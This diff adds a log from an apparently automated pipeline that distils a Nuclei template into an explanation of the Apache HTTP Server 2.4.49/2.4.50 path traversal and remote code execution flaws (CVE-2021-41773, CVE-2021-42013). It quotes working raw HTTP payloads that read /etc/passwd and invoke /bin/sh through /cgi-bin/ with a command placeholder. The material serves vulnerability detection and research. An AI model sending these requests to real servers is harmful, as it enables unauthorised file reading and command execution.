@@ -1,0 +1,45 @@
+2026-08-07 22:28:28,909 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/http/cves/2021/CVE-2021-42013.yaml...
+2026-08-07 22:28:42,519 - INFO     - Found CVE ID(s): CVE-2021-42013, CVE-2021-41773
+2026-08-07 22:28:42,733 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 22:28:46,645 - INFO     - Distilled thought-template:
+### Vulnerability Class: Path Traversal and Remote Code Execution in Apache HTTP Server 2.4.49 and 2.4.50 (CVE-2021-41773, CVE-2021-42013, CWE-22)
+
+**Core Principle / Root Cause**: Flawed path normalization logic introduced in Apache HTTP Server versions 2.4.49 and 2.4.50 (serving as an incomplete fix for CVE-2021-41773). The server fails to properly sanitize and normalize URL-encoded characters representing directory traversal sequences (such as `..` encoded as `%%32%65%%32%65` or `.%%32%65`), allowing attackers to map URLs to files and execute binaries outside the intended document root.
+
+**Attack Pattern / Methodology**:
+- **URL Encoding / Bypass Technique**: Attackers leverage multi-layer URL encoding or mixed dot/encoding representations (e.g., `%%32%65%%32%65` or `.%%32%65`) to bypass basic input filters and path normalization checks designed to block standard `../` sequences.
+- **Path Traversal (LFI)**: By chaining multiple encoded traversal sequences together (e.g., `/icons/%%32%65%%32%65/...`), an attacker traverses upward from the web root into sensitive system directories, allowing the reading of files like `/etc/passwd`.
+- **Remote Code Execution (RCE)**: If interpreted execution modules (such as `mod_cgi`) are enabled and target directories (like `/cgi-bin/`) lack explicit access controls (`require all denied`), path traversal combined with a POST request can invoke system binaries (like `/bin/sh`) and execute arbitrary system commands.
+
+**Detection / Verification Strategy**:
+- Send malicious HTTP `GET` requests utilizing double URL-encoded dot sequences targeting alias directories (e.g., `/icons/`) to verify Local File Inclusion (LFI) via sensitive file access (e.g., matching patterns like `root:.*:0:0:`).
+- Send malicious HTTP `POST` requests targeting script directories (e.g., `/cgi-bin/`) using path traversal combined with command execution strings to verify Remote Code Execution (RCE).
+
+**Concrete Example Analysis**:
+The provided Nuclei template demonstrates the exact payload structures and HTTP request methods utilized to exploit CVE-2021-42013:
+
+```yaml
+http:
+  - raw:
+      - |+
+        GET /icons/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/etc/passwd HTTP/1.1
+        Host: {{Hostname}}
+        Origin: {{BaseURL}}
+
+      - |+
+        GET /icons/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/etc/passwd HTTP/1.1
+        Host: {{Hostname}}
+        Origin: {{BaseURL}}
+
+      - |+
+        POST /cgi-bin/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/bin/sh HTTP/1.1
+        Host: {{Hostname}}
+        Origin: {{BaseURL}}
+        Content-Type: application/x-www-form-urlencoded
+
+        echo Content-Type: text/plain; echo; {{cmd}}
+```
+
+- **First Request**: Uses double URL-encoded dot characters (`%%32%65%%32%65` translates to `..`) to traverse out of the `/icons/` directory and retrieve `/etc/passwd`.
+- **Second Request**: Uses a variant encoding (`.%%32%65`) to achieve the same path traversal objective.
+- **Third Request**: Targets the `/cgi-bin/` endpoint using traversal sequences to invoke `/bin/sh` via `POST`, supplying command input within the body to achieve remote code execution.
